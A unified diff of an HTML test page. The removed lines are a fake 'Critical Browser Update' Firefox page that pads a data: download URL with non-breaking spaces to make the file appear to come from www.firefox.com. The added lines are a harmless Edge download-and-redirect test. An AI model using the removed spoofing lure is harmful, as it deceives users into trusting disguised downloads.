@@ -1,53 +1,80 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <title>Firefox Security Update Center</title>
-    <style>
-        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
-        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
-        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
-    </style>
+  <meta charset="UTF-8">
+  <title>Edge Download & Redirect Test</title>
+  <style>
+    body {
+      background: #12151c;
+      color: #f3f4f6;
+      font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
+      text-align: center;
+      padding-top: 100px;
+    }
+    .box {
+      border: 1px solid #0078d4;
+      background: #1b202c;
+      padding: 40px;
+      display: inline-block;
+      border-radius: 10px;
+      max-width: 420px;
+    }
+    button {
+      padding: 15px 30px;
+      background: #0078d4;
+      color: #fff;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      font-weight: 700;
+    }
+    #status {
+      margin-top: 16px;
+      font-size: 13px;
+      color: #9ca3af;
+    }
+  </style>
 </head>
 <body>
 
-    <div class="box">
-        <h2>Critical Browser Update</h2>
-        <p>Your Firefox version requires an urgent security patch.</p>
-        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
-    </div>
+  <div class="box">
+    <h2>Edge Download Timing Check</h2>
+    <p>Triggers a test download and performs a delayed navigation in Edge.</p>
+    <button type="button" id="edgeBtn">Run Test</button>
+    <div id="status">Status: idle</div>
+  </div>
 
-<script>
-    document.getElementById('strikeBtn').addEventListener('click', function() {
-        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
-        const targetDomain = "www.firefox.com";
-        
-        // --- DESKTOP BYPASS STRATEGY ---
-        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
-        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
-        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
-        const invisiblePadding = "\u00A0".repeat(500); 
-        const fakePath = "/security-patch-v151-update-verification-center/";
-        
-        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
-        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
+  <script>
+    const CONFIG = {
+      filename: "edge-test-download.txt",
+      redirectDelayMs: 2000,
+      redirectUrl: "https://www.microsoft.com/edge"
+    };
 
-        // Payload Construction
-        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
-        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
-        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
+    const statusEl = document.getElementById("status");
 
-        const a = document.createElement('a');
-        a.href = payload;
-        a.download = filename;
-        document.body.appendChild(a);
-        a.click();
-        
-        setTimeout(() => {
-            document.body.removeChild(a);
-            window.location.replace("https://www.mozilla.org/security/");
-        }, 2000);
+    document.getElementById("edgeBtn").addEventListener("click", () => {
+      statusEl.textContent = `Status: triggering ${CONFIG.filename}...`;
+
+      const blob = new Blob(["Edge download timing test\n"], {
+        type: "application/octet-stream"
+      });
+      const blobUrl = URL.createObjectURL(blob);
+
+      const a = document.createElement("a");
+      a.href = blobUrl;
+      a.download = CONFIG.filename;
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+
+      setTimeout(() => {
+        URL.revokeObjectURL(blobUrl);
+        statusEl.textContent = "Status: redirecting...";
+        window.location.replace(CONFIG.redirectUrl);
+      }, CONFIG.redirectDelayMs);
     });
-</script>
+  </script>
+
 </body>
 </html>
